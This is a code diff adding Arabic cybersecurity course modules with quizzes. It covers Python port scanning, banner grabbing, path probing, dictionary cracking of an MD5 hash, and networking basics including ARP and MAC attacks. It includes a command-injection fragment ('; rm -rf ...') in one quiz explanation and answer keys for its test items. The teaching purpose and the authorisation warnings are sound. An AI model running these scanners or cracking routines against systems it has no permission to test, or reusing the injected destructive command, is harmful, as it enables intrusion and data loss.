+['أين تجرب أنماط regex بسهولة؟',['regex101.com','facebook.com','apt','nmap'],0,'مع شرح لكل جزء.']]},
+
+{id:'py-cyber',t:'بايثون للأمن السيبراني: ابنِ أدواتك',sub:'المقابس socket وفاحص المنافذ، جلب البانر، الطلبات للويب، الهاش وكسر كلمات المرور، تشغيل الأوامر، وأخلاقيات استخدام الأدوات.',vids:V('pycyber',[1,14],'بايثون للأمن الحلقة'),
+pages:[
+{h:'المقابس socket: أساس كل أداة شبكة',b:`<p>المقبس Socket نقطة اتصال: عنوان IP + منفذ. معه تستطيع التحدث مع أي خدمة مباشرة.<\/p>
+${py(`import socket
+s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)  # IPv4 + TCP
+s.settimeout(1)
+result = s.connect_ex(("127.0.0.1", 22))   # 0 = مفتوح
+print("مفتوح" if result == 0 else "مغلق")
+s.close()`,`مفتوح`)}
+${cmp(['الثابت','المعنى'],[['AF_INET / AF_INET6','IPv4 / IPv6'],['SOCK_STREAM','TCP موثوق'],['SOCK_DGRAM','UDP سريع']])}`},
+{h:'فاحص منافذ متعدد الخيوط',b:`${py(`import socket
+from concurrent.futures import ThreadPoolExecutor
+
+def scan(port, host="127.0.0.1"):
+    with socket.socket() as s:
+        s.settimeout(0.5)
+        if s.connect_ex((host, port)) == 0:
+            return port
+
+with ThreadPoolExecutor(100) as pool:
+    for p in pool.map(scan, range(1, 1025)):
+        if p: print(f"[+] {p}/tcp open")`,`[+] 22/tcp open
+[+] 631/tcp open`)}
+<p>الخيوط <b>Threads<\/b> تجعل الفحص أسرع بمئة مرة لأن أغلب الوقت انتظار للرد. هذه فكرة أدوات مثل Nmap وMasscan.<\/p>
+${warn('افحص فقط أجهزتك أو أهدافاً لديك إذن مكتوب بفحصها، أو مختبرات مثل TryHackMe وHack The Box. فحص الآخرين بلا إذن مخالف للقانون في أغلب الدول.')}`},
+{h:'جلب البانر Banner Grabbing',b:`${py(`import socket
+with socket.create_connection(("192.168.56.101", 21), timeout=2) as s:
+    print(s.recv(1024).decode(errors="ignore"))`,`220 (vsFTPd 2.3.4)`)}
+<p>كثير من الخدمات تعلن اسمها وإصدارها عند الاتصال. الإصدار vsFTPd 2.3.4 مشهور بباب خلفي، والمختبر يبحث عن الإصدار في قواعد الثغرات مثل <b>Exploit-DB<\/b> وCVE.<\/p>
+${tip('كمدافع: أخفِ أرقام الإصدارات من البانرات (مثل ServerTokens Prod في Apache) وحدّث الخدمات.')}`},
+{h:'الويب مع requests',b:`${py(`import requests
+r = requests.get("https://example.com", timeout=5)
+print(r.status_code, r.headers.get("Server"))
+
+for path in ["admin", "backup", "robots.txt"]:
+    res = requests.get(f"https://example.com/{path}", timeout=5)
+    if res.status_code != 404:
+        print("[+] موجود:", path, res.status_code)`,`200 ECAcc
+[+] موجود: robots.txt 200`)}
+<p>هذا أبسط شكل لأدوات <b>اكتشاف المسارات<\/b> مثل Gobuster وffuf. وتستطيع إرسال POST ونماذج دخول وترويسات وكوكيز.<\/p>`},
+{h:'الهاش وكسر كلمات المرور',b:`${py(`import hashlib
+target = "5f4dcc3b5aa765d61d8327deb882cf99"   # MD5 مسرّب
+for word in ["123456", "admin", "password", "qwerty"]:
+    if hashlib.md5(word.encode()).hexdigest() == target:
+        print("[+] كلمة المرور:", word)
+        break`,`[+] كلمة المرور: password`)}
+<p>هذا <b>هجوم القاموس Dictionary Attack<\/b>: نحسب هاش كل كلمة ونقارنه. لهذا MD5 بلا Salt ضعيف جداً، والحماية الحقيقية: <b>bcrypt أو Argon2 مع Salt<\/b> وكلمات مرور طويلة.<\/p>
+${py(`import subprocess
+out = subprocess.run(["whoami"], capture_output=True, text=True)
+print(out.stdout)`,`kali`)}
+${warn('لا تمرر مدخلات المستخدم إلى subprocess مع shell=True أبداً: هذه ثغرة حقن أوامر Command Injection.')}`},
+{h:'مشروعك القادم',b:`${steps(['طوّر فاحص المنافذ ليقرأ الهدف ونطاق المنافذ من سطر الأوامر (argparse).','أضف جلب البانر لكل منفذ مفتوح واحفظ النتائج في ملف JSON.','اكتب محلل سجلات: يقرأ auth.log ويطبع أكثر 10 عناوين فشل دخولها.','اكتب أداة تفحص ترويسات الأمان لموقع (HSTS، CSP، X-Frame-Options).','ارفع مشاريعك على GitHub: هي سيرتك الذاتية كمختص أمن.'])}
+${note('مكتبات ستقابلها لاحقاً: scapy لبناء الحزم، paramiko لـ SSH، pwntools لـ CTF، Impacket لبيئات ويندوز.')}`}],
+bank:[
+['ما ناتج connect_ex إذا كان المنفذ مفتوحاً؟',['0','1','True','-1'],0,'0 يعني نجاح الاتصال.'],
+['SOCK_STREAM يعني:',['UDP','TCP','ICMP','HTTP'],1,'تدفق موثوق.'],
+['لماذا نستخدم الخيوط Threads في فاحص المنافذ؟',['لتقليل الدقة','لأن أغلب الوقت انتظار، فنفحص منافذ كثيرة بالتوازي','لتشفير الفحص','إلزامية'],1,'أسرع بكثير.'],
+['ما فائدة Banner Grabbing؟',['حذف الخدمة','معرفة اسم الخدمة وإصدارها للبحث عن ثغراتها','تسريع الشبكة','تشفير الاتصال'],1,'الإصدار ← CVE.'],
+['أي مكتبة لإرسال طلبات HTTP بسهولة؟',['socket','requests','hashlib','os'],1,'requests.'],
+['لماذا MD5 بلا Salt ضعيف لتخزين كلمات المرور؟',['لأنه بطيء','لأنه سريع جداً ونفس الكلمة تعطي نفس الهاش، فيسهل كسره بالقوائم','لأنه مشفر','لأنه طويل'],1,'استخدم bcrypt/Argon2.'],
+['ما الخطر في subprocess مع shell=True ومدخلات المستخدم؟',['بطء','حقن أوامر Command Injection','لا خطر','استهلاك ذاكرة'],1,'المستخدم يضيف ; rm -rf ...'],
+{t:'in',q:'اكتب السطر الذي يستورد مكتبة المقابس',a:['import socket'],ph:'import ...',e:'socket.'},
+{t:'in',q:'ما رمز حالة HTTP الذي يعني «غير موجود»؟',a:['404'],ph:'رقم',e:'404 Not Found.'},
+{t:'tf',q:'فحص منافذ موقع أي شركة بلا إذن مسموح ما دمت لم تخترقه.',a:false,e:'يحتاج إذناً مكتوباً.'},
+{t:'tf',q:'hashlib.md5 يحتاج بايتات، لذلك نستخدم word.encode().',a:true,e:'الهاش يعمل على bytes.'},
+{t:'ord',q:'رتّب منطق هجوم القاموس',o:['اقرأ الهاش المستهدف','خذ كلمة من القائمة','احسب هاشها','قارن: إن تطابق اطبعها وتوقف'],e:'تكرار حتى التطابق.'},
+{sc:1,q:'فحصت جهازك في المختبر فظهر البانر 220 (vsFTPd 2.3.4). ما خطوتك التالية كمختبر؟',o:['تجاهله','البحث عن الإصدار في Exploit-DB وCVE','حذف FTP من جهازك','إعادة الفحص 100 مرة'],a:1,e:'هذا الإصدار يحتوي باباً خلفياً مشهوراً.'},
+['أداة احترافية تقوم بنفس فكرة فاحص المنافذ:',['Nmap','Excel','Photoshop','Vim'],0,'Nmap.']]}
+];
+// ================= v2.1: الشبكات بالتفصيل =================
+const SVG_OSI=`<svg viewBox="0 0 360 250" font-size="11" text-anchor="middle">
+${[['7','التطبيقات Application','HTTP DNS SSH','#e94f64'],['6','العرض Presentation','TLS ترميز ضغط','#ff7a59'],['5','الجلسة Session','فتح وإدارة الجلسات','#ff9f1c'],['4','النقل Transport','TCP UDP منافذ','#ffd166'],['3','الشبكة Network','IP توجيه Router','#17b890'],['2','ربط البيانات Data Link','MAC Switch','#4c8dff'],['1','الفيزيائية Physical','كابلات إشارات Hub','#7a5cff']].map(([n,a,b,c],i)=>`<rect x="10" y="${6+i*34}" width="340" height="30" rx="8" fill="${c}"/><text x="30" y="${26+i*34}" fill="#fff" font-weight="800" font-size="14">${n}<\/text><text x="250" y="${25+i*34}" fill="#fff" font-weight="700">${a}<\/text><text x="105" y="${25+i*34}" fill="#fff">${b}<\/text>`).join('')}
+<\/svg>`;
+const SVG_ENCAP=`<svg viewBox="0 0 360 150" font-size="10" text-anchor="middle" font-family="JetBrains Mono,monospace">
+<rect x="150" y="8" width="120" height="24" rx="5" fill="#e94f64"/><text x="210" y="24" fill="#fff">Data البيانات<\/text>
+<rect x="100" y="42" width="50" height="24" rx="5" fill="#ffd166"/><text x="125" y="58">TCP<\/text><rect x="150" y="42" width="120" height="24" rx="5" fill="#f6b3bd"/><text x="210" y="58">Segment<\/text>
+<rect x="50" y="76" width="50" height="24" rx="5" fill="#17b890"/><text x="75" y="92" fill="#fff">IP<\/text><rect x="100" y="76" width="170" height="24" rx="5" fill="#fff1c7"/><text x="185" y="92">Packet<\/text>
+<rect x="6" y="110" width="44" height="24" rx="5" fill="#4c8dff"/><text x="28" y="126" fill="#fff">MAC<\/text><rect x="50" y="110" width="220" height="24" rx="5" fill="#d8f5ec"/><text x="160" y="126">Frame<\/text><rect x="270" y="110" width="40" height="24" rx="5" fill="#4c8dff"/><text x="290" y="126" fill="#fff">FCS<\/text>
+<text x="335" y="24" fill="#55716d">L7<\/text><text x="335" y="58" fill="#55716d">L4<\/text><text x="335" y="92" fill="#55716d">L3<\/text><text x="335" y="126" fill="#55716d">L2<\/text>
+<\/svg>`;
+const SVG_HS=`<svg viewBox="0 0 360 170" font-size="12" text-anchor="middle" font-family="JetBrains Mono,monospace">
+<defs><marker id="ha" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="6" markerHeight="6" orient="auto"><path d="M0 0L10 5L0 10z" fill="#55716d"/><\/marker><\/defs>
+<rect x="10" y="6" width="80" height="28" rx="8" fill="#4c8dff"/><text x="50" y="25" fill="#fff">العميل<\/text>
+<rect x="270" y="6" width="80" height="28" rx="8" fill="#17b890"/><text x="310" y="25" fill="#fff">الخادم<\/text>
+<path d="M50 34 V165 M310 34 V165" stroke="#c9d6d3" stroke-width="2"/>
+<path d="M52 56 L306 80" stroke="#4c8dff" stroke-width="2.5" marker-end="url(#ha)"/><text x="180" y="58" fill="#4c8dff" font-weight="700">1. SYN<\/text>
+<path d="M308 96 L54 120" stroke="#17b890" stroke-width="2.5" marker-end="url(#ha)"/><text x="180" y="98" fill="#17b890" font-weight="700">2. SYN-ACK<\/text>
+<path d="M52 136 L306 156" stroke="#4c8dff" stroke-width="2.5" marker-end="url(#ha)"/><text x="180" y="138" fill="#4c8dff" font-weight="700">3. ACK<\/text>
+<\/svg>`;
+const SVG_TOPO=`<svg viewBox="0 0 360 120" font-size="11" text-anchor="middle">
+<g><circle cx="60" cy="50" r="12" fill="#17b890"/>${[[20,20],[100,20],[20,80],[100,80]].map(([x,y])=>`<path d="M60 50 L${x} ${y}" stroke="#9fb5b0" stroke-width="2"/><circle cx="${x}" cy="${y}" r="8" fill="#4c8dff"/>`).join('')}<text x="60" y="112">نجمية Star<\/text><\/g>
+<g><path d="M140 50 H220" stroke="#55716d" stroke-width="4"/>${[150,175,200].map(x=>`<path d="M${x} 50 V25" stroke="#9fb5b0" stroke-width="2"/><circle cx="${x}" cy="22" r="8" fill="#4c8dff"/>`).join('')}<text x="180" y="112">ناقل Bus<\/text><\/g>
+<g>${(()=>{const p=[[300,20],[335,45],[322,85],[278,85],[265,45]];return p.map(([x,y],i)=>{const q=p.map(z=>z);return q.filter((_,j)=>j>i).map(([a,b])=>`<path d="M${x} ${y} L${a} ${b}" stroke="#9fb5b0" stroke-width="1.5"/>`).join('')}).join('')+p.map(([x,y])=>`<circle cx="${x}" cy="${y}" r="8" fill="#4c8dff"/>`).join('')})()}<text x="300" y="112">شبكية Mesh<\/text><\/g>
+<\/svg>`;
+const SVG_NAT=`<svg viewBox="0 0 360 130" font-size="10" text-anchor="middle" font-family="JetBrains Mono,monospace">
+<defs><marker id="na" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="6" markerHeight="6" orient="auto"><path d="M0 0L10 5L0 10z" fill="#55716d"/><\/marker><\/defs>
+${[['192.168.1.10',20],['192.168.1.11',62],['192.168.1.12',104]].map(([ip,y])=>`<rect x="6" y="${y-14}" width="92" height="26" rx="6" fill="#e6f0ff"/><text x="52" y="${y+3}">${ip}<\/text><path d="M100 ${y} L148 62" stroke="#9fb5b0" stroke-width="1.5"/>`).join('')}
+<rect x="150" y="42" width="70" height="40" rx="10" fill="#17b890"/><text x="185" y="60" fill="#fff" font-size="11">Router<\/text><text x="185" y="74" fill="#fff">NAT/PAT<\/text>
+<path d="M222 62 H262" stroke="#55716d" stroke-width="3" marker-end="url(#na)"/>
+<rect x="264" y="46" width="90" height="32" rx="8" fill="#ffd166"/><text x="309" y="60">الإنترنت<\/text><text x="309" y="72">203.0.113.5<\/text>
+<text x="185" y="112" fill="#55716d" font-size="10">عدة عناوين خاصة ← عنوان عام واحد بمنافذ مختلفة<\/text>
+<\/svg>`;
+const SVG_SUB=`<svg viewBox="0 0 360 120" font-family="JetBrains Mono,monospace" font-size="10" text-anchor="middle">
+<text x="180" y="16" font-size="11">192.168.10.0/26 ← قناع 255.255.255.192<\/text>
+${[['.0 – .63','.1 – .62','#17b890'],['.64 – .127','.65 – .126','#4c8dff'],['.128 – .191','.129 – .190','#7a5cff'],['.192 – .255','.193 – .254','#e94f64']].map(([r,h,c],i)=>`<rect x="${6+i*88}" y="28" width="84" height="76" rx="10" fill="${c}"/><text x="${48+i*88}" y="48" fill="#fff" font-weight="700">شبكة ${i+1}<\/text><text x="${48+i*88}" y="66" fill="#fff">${r}<\/text><text x="${48+i*88}" y="84" fill="#fff" font-size="9">أجهزة ${h}<\/text><text x="${48+i*88}" y="98" fill="#fff" font-size="9">62 جهازاً<\/text>`).join('')}
+<\/svg>`;
+const NV=(a,b,c)=>[...(a?V('netplus',a,'Network+'):[]),...(b?V('chuck',b,'NetworkChuck'):[]),...(c?V('ccna',c,'CCNA وليد'):[])];
+
+MODS.networking=[
+{id:'net-intro',t:'ما هي الشبكة؟ الأنواع والطوبولوجيا',sub:'لماذا نبني الشبكات، العميل والخادم، LAN وWAN وغيرها، الطوبولوجيات، وجولة في الإنترنت الحقيقي.',vids:NV([1,3],[1,3],[2,3]),
+pages:[
+{h:'الشبكة ببساطة',b:`${fig('imap','خريطة لجزء من الإنترنت: كل خط مسار بين شبكات')}
+<p><b>الشبكة<\/b> جهازان أو أكثر متصلان ليتبادلا البيانات والموارد: ملفات، طابعة، إنترنت. والإنترنت «شبكة الشبكات»: ملايين الشبكات متصلة ببعضها.<\/p>
+${cmp(['النموذج','الفكرة','مثال'],[['عميل/خادم Client/Server','جهاز مركزي يقدم الخدمة والبقية يطلبونها','متصفحك ← خادم موقع'],['ند للند Peer-to-Peer','كل جهاز عميل وخادم معاً','تورنت، مشاركة ملفات بين حاسوبين']])}`},
+{h:'أنواع الشبكات حسب الحجم',b:`${cmp(['النوع','النطاق','مثال'],[['PAN','شخصي، أمتار','سماعة بلوتوث مع هاتفك'],['LAN','محلي: بيت، مكتب، مبنى','شبكة الواي فاي في بيتك'],['WLAN','LAN لاسلكية','Wi-Fi'],['CAN','حرم جامعي','عدة مبانٍ متصلة'],['MAN','مدينة','شبكة بلدية أو مزود في مدينة'],['WAN','دول وقارات','الإنترنت، فروع شركة في دول مختلفة'],['SAN','شبكة تخزين','أقراص مركز البيانات']])}
+${fig('subcable','مقطع كابل بحري: الإنترنت بين القارات يمر عبر كابلات تحت المحيط')}`},
+{h:'الطوبولوجيا: شكل التوصيل',b:`${dg(SVG_TOPO,'أشهر أشكال توصيل الأجهزة')}
+${cmp(['الشكل','المزايا','العيوب'],[['نجمية Star','سهلة الإدارة، عطل جهاز لا يوقف البقية','المركز (Switch) نقطة فشل واحدة'],['ناقل Bus','رخيصة قديماً','عطل الكابل يوقف الكل، تصادمات'],['حلقية Ring','منتظمة','انقطاع واحد يوقفها (إلا المزدوجة)'],['شبكية Mesh','تكرار ومرونة عالية','مكلفة وكثيرة الكابلات'],['هجينة Hybrid','تجمع الأفضل','معقدة']])}
+${tip('أغلب الشبكات اليوم نجمية: كل الأجهزة إلى Switch. وقلب الإنترنت يشبه الشبكية: طرق بديلة كثيرة.')}`},
+{h:'لماذا الشبكات أساس الأمن؟',b:`${fig('srvroom','مركز بيانات: آلاف الخوادم متصلة بشبكة عالية السرعة')}
+<p>كل هجوم تقريباً يمر عبر الشبكة: الفحص، الاستغلال، سرقة البيانات، التحكم عن بعد. لذلك:<\/p>
+${steps(['المختبر يحتاج فهم الشبكة ليجد الأجهزة والخدمات ويصل إليها.','المدافع يحتاجها ليقسم الشبكة ويراقب حركة البيانات ويكتشف الغريب.','محلل SOC يقرأ سجلات الجدار الناري وحزم Wireshark يومياً.'])}`}],
+bank:[
+['شبكة واي فاي في بيتك من نوع:',['WAN','LAN/WLAN','MAN','SAN'],1,'محلية.'],
+['أي نوع يغطي دولاً وقارات؟',['PAN','LAN','WAN','CAN'],2,'Wide Area Network.'],
+['سماعة بلوتوث مع الهاتف مثال على:',['PAN','MAN','WAN','SAN'],0,'شبكة شخصية.'],
+['ما عيب الطوبولوجيا النجمية؟',['عطل جهاز يوقف الكل','الجهاز المركزي نقطة فشل واحدة','صعبة الإدارة','لا تُستخدم'],1,'إذا تعطل الـ Switch تتوقف.'],
+['أي طوبولوجيا توفر أكبر تكرار ومرونة؟',['Bus','Ring','Mesh','Star'],2,'روابط كثيرة.'],
+['تصفح موقع ويب مثال على نموذج:',['ند للند','عميل/خادم','Bus','PAN'],1,'المتصفح يطلب من الخادم.'],
+{t:'in',q:'ما اختصار الشبكة المحلية بالإنجليزية؟',a:['lan'],ph:'3 أحرف',e:'Local Area Network.'},
+{t:'tf',q:'الإنترنت بين القارات يمر أساساً عبر كابلات بحرية.',a:true,e:'وليس الأقمار الصناعية في الغالب.'},
+{t:'tf',q:'شبكة التورنت مثال على عميل/خادم.',a:false,e:'ند للند.'},
+{t:'ord',q:'رتّب الشبكات من الأصغر للأكبر',o:['PAN','LAN','MAN','WAN'],e:'حسب النطاق الجغرافي.'},
+{sc:1,q:'شركة لها فرع في بغداد وآخر في دبي وتريد ربطهما. ما نوع الشبكة؟',o:['PAN','LAN','WAN','SAN'],a:2,e:'المسافة بين دول = WAN.'},
+['شبكة مخصصة لأقراص التخزين في مركز البيانات:',['SAN','PAN','CAN','WLAN'],0,'Storage Area Network.']]},
+
+{id:'net-models',t:'نموذج OSI وTCP/IP والمنافذ',sub:'الطبقات السبع ووظيفة كل طبقة، التغليف، نموذج TCP/IP، TCP مقابل UDP، المصافحة الثلاثية، والمنافذ الشهيرة.',vids:NV([4,6],[4,5],[47,47]),
+pages:[
+{h:'نموذج OSI: سبع طبقات',b:`${dg(SVG_OSI,'طبقات OSI من 7 (الأعلى) إلى 1 (الأسفل)')}
+<p>OSI إطار لفهم الشبكات: كل طبقة لها وظيفة وتخدم الطبقة التي فوقها. لحفظها من الأسفل: <b>P<\/b>lease <b>D<\/b>o <b>N<\/b>ot <b>T<\/b>hrow <b>S<\/b>ausage <b>P<\/b>izza <b>A<\/b>way.<\/p>
+${cmp(['الطبقة','اسم البيانات','الجهاز','هجوم مثال'],[['7-5','Data','جدار ناري للتطبيقات WAF','SQL Injection، تصيد'],['4 النقل','Segment','جدار ناري','SYN Flood، فحص المنافذ'],['3 الشبكة','Packet','Router','IP Spoofing'],['2 ربط البيانات','Frame','Switch','ARP Spoofing، MAC Flooding'],['1 الفيزيائية','Bits','Hub، كابل','قطع الكابل، التنصت']])}`},
+{h:'التغليف Encapsulation',b:`${dg(SVG_ENCAP,'كل طبقة تضيف ترويستها عند الإرسال، وتُزال عند الاستقبال')}
+<p>عند الإرسال تنزل البيانات من الطبقة 7 إلى 1، وكل طبقة تضيف <b>ترويسة Header<\/b>: TCP يضيف المنافذ، IP يضيف العناوين، Ethernet يضيف MAC. عند الاستقبال يحدث العكس (<b>Decapsulation<\/b>).<\/p>
+${fig('wshark','Wireshark يعرض طبقات الحزمة واحدة فوق الأخرى')}`},
+{h:'نموذج TCP/IP',b:`${cmp(['TCP/IP','يقابل في OSI','بروتوكولات'],[['التطبيقات Application','7، 6، 5','HTTP، DNS، SSH، SMTP'],['النقل Transport','4','TCP، UDP'],['الإنترنت Internet','3','IP، ICMP، ARP*'],['الوصول للشبكة Network Access','2، 1','Ethernet، Wi-Fi']])}
+<p>OSI نموذج نظري للتعليم، وTCP/IP هو ما يعمل فعلياً في الإنترنت. (ARP يُصنف غالباً بين الطبقتين 2 و3.)<\/p>`},
+{h:'TCP مقابل UDP',b:`${dg(SVG_HS,'المصافحة الثلاثية: هكذا يبدأ كل اتصال TCP')}
+${cmp(['','TCP','UDP'],[['الاتصال','يبدأ بمصافحة','بلا مصافحة'],['الموثوقية','يضمن الوصول والترتيب ويعيد المفقود','لا يضمن'],['السرعة','أبطأ','أسرع'],['أمثلة','الويب، SSH، البريد، نقل الملفات','DNS، البث، الألعاب، VoIP، DHCP']])}
+<p>أعلام TCP: <code>SYN<\/code> بدء، <code>ACK<\/code> تأكيد، <code>FIN<\/code> إنهاء لطيف، <code>RST<\/code> قطع فوري، <code>PSH<\/code> و<code>URG<\/code>.<\/p>
+${note('فحص Nmap الخفي -sS يرسل SYN فقط: إذا رد الخادم SYN-ACK فالمنفذ مفتوح، ثم يقطع بـ RST قبل إكمال المصافحة. وهجوم SYN Flood يرسل آلاف SYN دون إكمال فيملأ ذاكرة الخادم.')}`},
+{h:'المنافذ الشهيرة',b:`<p>المنفذ Port رقم من 0 إلى 65535 يحدد <b>أي خدمة<\/b> داخل الجهاز. الـ IP هو العمارة والمنفذ رقم الشقة.<\/p>
+${cmp(['المنفذ','الخدمة','ملاحظة أمنية'],[['20/21','FTP','غير مشفر؛ البديل SFTP'],['22','SSH','هدف لهجمات التخمين'],['23','Telnet','غير مشفر إطلاقاً، عطّله'],['25','SMTP','إرسال البريد'],['53','DNS','UDP غالباً'],['67/68','DHCP','UDP'],['80 / 443','HTTP / HTTPS','443 مشفر بـ TLS'],['110 / 143','POP3 / IMAP','استقبال البريد'],['445','SMB','مشاركة ملفات ويندوز؛ استغله WannaCry'],['3306','MySQL','لا تكشفه للإنترنت'],['3389','RDP','سطح المكتب البعيد؛ هدف لبرامج الفدية']])}
+${cmp(['النطاق','الاسم'],[['0-1023','المنافذ المعروفة Well-known'],['1024-49151','المسجلة Registered'],['49152-65535','الديناميكية: يختارها العميل مؤقتاً']])}`}],
+bank:[
+['كم طبقة في نموذج OSI؟',['4','5','7','9'],2,'سبع.'],
+['في أي طبقة يعمل الـ Switch التقليدي؟',['1','2','3','4'],1,'يعمل بعناوين MAC.'],
+['في أي طبقة يعمل الـ Router؟',['2','3','4','7'],1,'يعمل بعناوين IP.'],
+['اسم وحدة البيانات في الطبقة 3:',['Frame','Packet','Segment','Bits'],1,'Packet.'],
+['اسم وحدة البيانات في الطبقة 2:',['Frame','Packet','Segment','Data'],0,'Frame.'],
+['أي بروتوكول نقل يضمن وصول البيانات بالترتيب؟',['UDP','TCP','IP','ICMP'],1,'TCP.'],
+['المنفذ 445 يخص:',['RDP','SMB','DNS','SSH'],1,'مشاركة ملفات ويندوز.'],
+['المنفذ 3389 يخص:',['RDP','MySQL','HTTP','FTP'],0,'سطح المكتب البعيد.'],
+['هجوم ARP Spoofing يستهدف أي طبقة؟',['1','2','4','7'],1,'ربط البيانات.'],
+{t:'in',q:'ما رقم منفذ HTTPS؟',a:['443'],ph:'رقم',e:'443.'},
+{t:'in',q:'ما رقم منفذ SSH؟',a:['22'],ph:'رقم',e:'22.'},
+{t:'tf',q:'DNS يستخدم UDP على المنفذ 53 في أغلب الاستعلامات.',a:true,e:'وTCP للردود الكبيرة ونقل المناطق.'},
+{t:'tf',q:'Telnet بروتوكول مشفر وآمن.',a:false,e:'يرسل كل شيء نصاً واضحاً.'},
+{t:'ord',q:'رتّب المصافحة الثلاثية',o:['SYN','SYN-ACK','ACK'],e:'ثم يبدأ تبادل البيانات.'},
+{t:'ord',q:'رتّب طبقات OSI من الأسفل للأعلى',o:['الفيزيائية','ربط البيانات','الشبكة','النقل','الجلسة','العرض','التطبيقات'],e:'Please Do Not Throw Sausage Pizza Away.'},
+{sc:1,q:'في Wireshark ترى آلاف حزم SYN من عناوين مختلفة نحو خادمك دون ACK. ما الذي يحدث؟',o:['تحديث عادي','هجوم SYN Flood لحجب الخدمة','نسخ احتياطي','فحص DNS'],a:1,e:'يملأ جدول الاتصالات نصف المفتوحة. الحل: SYN Cookies وحماية DDoS.'},
+['أي علم TCP يقطع الاتصال فوراً؟',['FIN','RST','ACK','PSH'],1,'Reset.']]},
+
+{id:'net-media',t:'الكابلات والأجهزة وEthernet',sub:'الكابلات النحاسية والألياف والموصلات، أجهزة الشبكة Hub وSwitch وRouter وAP والجدار الناري، عناوين MAC، Ethernet وARP، وPoE.',vids:NV([7,9],[11,13]),
+pages:[
+{h:'الكابلات النحاسية',b:`${figs(['cat6','كابل Ethernet بأزواج ملتوية'],['rj','موصلات RJ: الكبير RJ45 للشبكة والصغير RJ11 للهاتف'],['coax','كابل محوري Coaxial'])}
+${cmp(['الفئة','السرعة','أقصى طول'],[['Cat5e','1 Gbps','100 م'],['Cat6','1 Gbps (10G لمسافة 55 م)','100 م'],['Cat6a','10 Gbps','100 م'],['Cat8','25-40 Gbps','30 م (مراكز البيانات)']])}
+<p><b>الزوج الملتوي Twisted Pair<\/b>: الالتواء يقلل التداخل الكهرومغناطيسي. <b>UTP<\/b> غير مدرّع وهو الأشيع، و<b>STP<\/b> مدرّع للبيئات الصناعية. والكابل المحوري للإنترنت عبر التلفزيون والكاميرات القديمة.<\/p>
+${fig('cabletest','جهاز فحص الكابلات: يكشف الأسلاك المقطوعة أو المعكوسة')}`},
+{h:'الألياف الضوئية',b:`${figs(['fiber','الألياف تنقل البيانات بالضوء'],['fiberc','موصلات الألياف'],['sfp','وحدة SFP لتوصيل الألياف بالـ Switch'])}
+${cmp(['','أحادية النمط Single-mode','متعددة الأنماط Multi-mode'],[['اللب','رفيع جداً (9 ميكرون)','أعرض (50/62.5)'],['المسافة','عشرات الكيلومترات','مئات الأمتار'],['الضوء','ليزر','LED/VCSEL'],['الاستخدام','بين المدن والمزودين','داخل المباني ومراكز البيانات']])}
+<p>مزايا الألياف: سرعات هائلة، مسافات طويلة، لا تتأثر بالتداخل الكهربائي، و<b>أصعب في التنصت<\/b> من النحاس. موصلات شائعة: LC وSC وST.<\/p>`},
+{h:'أجهزة الشبكة',b:`${figs(['hub','Hub قديم: يكرر كل شيء لكل المنافذ'],['router','Router كبير لمزود خدمة'],['ap','نقطة وصول لاسلكية AP'])}
+${cmp(['الجهاز','الطبقة','ماذا يفعل؟'],[['Hub','1','يكرر الإشارة لكل المنافذ (غبي، وكل الأجهزة ترى كل البيانات)'],['Switch','2','يرسل الإطار للمنفذ الصحيح فقط حسب جدول MAC'],['Router','3','يوجه الحزم بين شبكات مختلفة بعناوين IP'],['Access Point','2','يربط الأجهزة اللاسلكية بالشبكة السلكية'],['Firewall','3-7','يسمح أو يمنع الحركة حسب القواعد'],['Modem','1','يحول الإشارة بين شبكة المزود وشبكتك'],['Patch Panel','1','لوحة تنظيم نهايات الكابلات في غرفة الشبكة']])}
+${figs(['patch','لوحة Patch Panel في خزانة الشبكة'],['rack','وحدات الرف Rack Unit لقياس الأجهزة'])}`},
+{h:'Ethernet وعناوين MAC',b:`<p><b>MAC<\/b> عنوان فيزيائي من 48 بت يُكتب ست عشرياً مثل <code>08:00:27:AA:BB:CC<\/code>. أول 3 بايتات <b>OUI<\/b> تحدد الشركة المصنعة.<\/p>
+<p>الـ Switch يتعلم: عندما يصله إطار من منفذ، يسجل MAC المرسل في <b>جدول CAM<\/b>. ثم يرسل الإطارات لكل MAC إلى منفذه فقط.<\/p>
+${cmp(['الهجوم','الفكرة','الدفاع'],[['MAC Flooding','إغراق جدول CAM بعناوين وهمية فيتحول الـ Switch لـ Hub ويرى المهاجم كل شيء','Port Security'],['MAC Spoofing','انتحال MAC جهاز مسموح','802.1X'],['ARP Spoofing','ادعاء أن MAC المهاجم يملك IP البوابة، فتمر الحركة عبره (MITM)','Dynamic ARP Inspection، تشفير']])}
+<p><b>ARP<\/b>: «من يملك 192.168.1.1؟ أخبر 192.168.1.15» ← «أنا، عنواني aa:bb:...». يُخزن الرد في جدول ARP (<code>arp -a<\/code>).<\/p>`},
+{h:'PoE ونصائح عملية',b:`${fig('poe','نقاط وصول تعمل بالطاقة عبر كابل الشبكة PoE')}
+<p><b>PoE<\/b> يمرر الكهرباء مع البيانات في نفس الكابل: للكاميرات ونقاط الوصول والهواتف. المعايير: 802.3af (15.4W)، at (30W)، bt (حتى 90W).<\/p>
+${tip('أمنياً: منافذ الشبكة المكشوفة في الاستقبال أو قاعة الاجتماعات باب للمهاجم. عطّل المنافذ غير المستخدمة وفعّل 802.1X.')}`}],
+bank:[
+['أي جهاز يرسل البيانات لكل المنافذ دائماً؟',['Switch','Hub','Router','Firewall'],1,'لذلك هو غير آمن.'],
+['أي جهاز يوجه الحزم بين شبكات مختلفة؟',['Hub','Switch','Router','Modem'],2,'Router في الطبقة 3.'],
+['أقصى طول قياسي لكابل Cat6 للـ 1Gbps:',['10 م','100 م','500 م','2 كم'],1,'100 متر.'],
+['لماذا تُلوى الأسلاك في كابل Ethernet؟',['للتجميل','لتقليل التداخل','لزيادة الطول','للحماية من الماء'],1,'يلغي الضوضاء.'],
+['أي ألياف تقطع عشرات الكيلومترات؟',['Multi-mode','Single-mode','Cat6','Coaxial'],1,'أحادية النمط بالليزر.'],
+['كم بت في عنوان MAC؟',['32','48','64','128'],1,'48 بت.'],
+['ما الذي يحدد OUI في عنوان MAC؟',['المستخدم','الشركة المصنعة','الدولة','السرعة'],1,'أول 3 بايتات.'],
+['هجوم يجعل المهاجم وسيطاً بادعاء أنه البوابة عبر ARP:',['ARP Spoofing','SQLi','XSS','DDoS'],0,'Man-in-the-Middle.'],
